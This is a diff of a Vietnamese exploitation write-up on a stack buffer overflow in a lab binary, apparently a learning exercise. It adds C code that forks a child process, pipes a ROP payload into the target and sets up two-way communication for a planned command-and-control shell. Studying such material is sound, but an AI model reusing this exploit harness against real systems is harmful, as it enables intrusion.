@@ -23,8 +23,8 @@
   - [5.2 Gia công mã khai thác](#52-gia-công-mã-khai-thác)
     - [5.2.1 Soạn biến chứa địa chỉ Gadget](#521-soạn-biến-chứa-địa-chỉ-gadget)
     - [5.2.2 Gửi địa chỉ qua `memcpy()`, `memset()` và padding vào bộ đệm](#522-gửi-địa-chỉ-qua-memcpy-memset-và-padding-vào-bộ-đệm)
-    - [5.2.3 Đa tiến trình với `fork()` và `execl()`](#523-đa-tiến-trình-với-fork-và-execl)
-    - 5.2.4 C2 điều khiển shell với 2D communicate
+    - [5.2.3 Đa tiến trình và 2D communicate với `fork()` và `execl()`](#523-đa-tiến-trình-với-và-2d-communicate-fork-và-execl)
+    - 5.2.4 C2 điều khiển shell với 
 - 6.Khai thác và kết quả
   - 6.1 Chạy mã khai thác và cấu hình
   - 6.2 Kết quả
@@ -514,6 +514,65 @@ Tiếp nối quy trình ở mục vừa rồi, phần này sẽ gửi dữ liệ
 	offset += 8;
 ```
 
-từ đoạn lập trình trên, chúng tôi sẽ phân tích lại các dòng lệnh để khởi tạo chuỗi khai thác vào trong bộ đệm. Trước hết, nó sẽ khởi tạo một padding để làm tràn vùng nhớ đệm và tiếp tục lan sang đến return address, xong đó là sẽ thực hiện gán địa chỉ của Gadget `ret` cho mục đích căn chỉnh ngăn xếp. Kế tiếp, là một chuỗi điều khiển lần lượt thiết lập các cơ chế nhận đầu vào cho đến thực thi những gì mà nó lãnh được. Do đó, mô hình dự đoán mà chúng tôi vẽ nên tại mục [5.1](#51-tính-và-phân-tích-stack-để-soạn-gadget) là hoàn toàn có cơ sở. Vì vậy, phần này đã xem như hoàn tất, tiếp theo chúng tôi sẽ thiết lập một cơ chế tự động hóa cũng như làm phần quan trọng nhất của bảng điều khiển tại mục `5.2.3` để đóng góp cho việc thực hiện mục đích.
+từ đoạn lập trình trên, chúng tôi sẽ phân tích lại các dòng lệnh để khởi tạo chuỗi khai thác vào trong bộ đệm. Trước hết, nó sẽ khởi tạo một padding để làm tràn vùng nhớ đệm và tiếp tục lan sang đến return address, xong đó là sẽ thực hiện gán địa chỉ của Gadget `ret` cho mục đích căn chỉnh ngăn xếp. Kế tiếp, là một chuỗi điều khiển lần lượt thiết lập các cơ chế nhận đầu vào cho đến thực thi những gì mà nó lãnh được. Do đó, mô hình dự đoán mà chúng tôi vẽ nên tại mục [5.1](#51-tính-và-phân-tích-stack-để-soạn-gadget) là hoàn toàn có cơ sở.
 
-#### 5.2.3 Đa tiến trình với `fork()` và `execl()`
+Vì vậy, phần này đã xem như hoàn tất, tiếp theo chúng tôi sẽ thiết lập một cơ chế tự động hóa cũng như làm phần quan trọng nhất của bảng điều khiển tại mục `5.2.3` để đóng góp cho việc thực hiện mục đích.
+
+#### 5.2.3 Đa tiến trình và 2D communicate với `fork()` và `execl()`
+
+Nối tiếp mục trước, phần này chúng tôi sẽ thiết lập cơ chế tự gọi chương trình mục tiêu bằng cách tạo một tiến trình con để truyền dữ liệu vào, mục đích của chúng là sự tiện lợi cũng như có thể gửi và nhận dữ liệu, vì thế chúng rất quan trọng cho đoạn khai thác. Để làm được điều đó, chúng tôi sẽ dùng bốn cơ chế API của thư viện có sẵn trong Linux chẳng hạn như `dup2()`, `pipe()`, `fork()`, `execl()`. Trong đó:
+- `fork()`: là một API dùng để tạo một tiến trình con trong chương trình chính gọi là tiến trình cha.
+- `pipe()`: là một ống dẫn một chiều, dùng để dẫn các dữ liệu truyền sang giữa hai tiến trình cha và con. Chúng đi kèm với mã số file descriptor (fd) riêng để định danh.
+- `dup2()`: là một bộ chuyển đầu đọc/ghi giữa chương trình cha với con, chúng đi kèm với `pipe()` để tác động đến mã số file descriptor (fd).
+- `execl()`: là một API có chức năng ghi đè địa chỉ hiện tại và ánh xạ đến chương trình mục tiêu. Khi chạy thành công, toàn bộ vùng nhớ được cấp phát/kế thừa hay những điều liên quan đều bị đổi mới, trừ mã định danh tiến trình (PID).
+- `waitpid()`: là một hàm đợi tiến trình con, rất quan trọng khi thực hiện việc này. Vì để khởi tạo được một tiến trình con như thế, cần phải mất một khoảng thời gian, trong khi cha lại là chương trình chính nên nó vốn đã có sẵn tại kịch bản khai thác.
+
+với các hàm có sẵn này, có thể thiết lập một cơ chế đa tiến trình với mục đích vừa có thể tự động hóa lời gọi thực thi chương trình mục tiêu lẫn cung cấp sẵn chuỗi tải trọng trong bộ đệm vào nó, hơn nữa lại còn có thể thiết lập hai chiều đọc/ghi để giao tiếp giữa tiến trình cha/con, rất quan trọng cho bảng điều khiển sau này. Dựa vào đó, chúng tôi sẽ triển khai:
+
+```c
+	int pipefd[2]; //communicate 2D
+	int pipefd_child[2];
+
+	pipe(pipefd);
+	pipe(pipefd_child);
+
+	pid_t process = fork();
+
+	if(process == 0){
+		//child
+	
+		
+		close(pipefd[1]);
+		close(pipefd_child[0]);
+
+		dup2(pipefd_child[1],1);
+		dup2(pipefd[0],0); //cái này chuyển đầu đọc sang stdin, sở dĩ dùng dup2 + pipe là cho write trực tiếp, đỡ phải nhập tay
+
+		close(pipefd[0]);
+		close(pipefd_child[1]);
+
+		execl("./bof4","bof4",(char *)NULL);
+	}else if(process < 0){
+	
+		perror("[-] Failed create a process: ");
+		return -1;
+	}
+
+	close(pipefd[0]);
+	write(pipefd[1],buf,offset);
+	write(pipefd[1], "\n", 1);
+
+	int status;
+
+	//giao tiep 2 chieu
+	fd_set fds;
+	char temp[1000];
+
+	if (waitpid(process, &status, 0) == -1) { // cái này đợi chương trình con, cũng khá quan trọng
+        perror("waitpid");
+        return 1;
+    }
+
+	printf("[*] Send %d into the program\n", offset);
+	printf("[*] Process was created has PID: %d\n",process);
+```
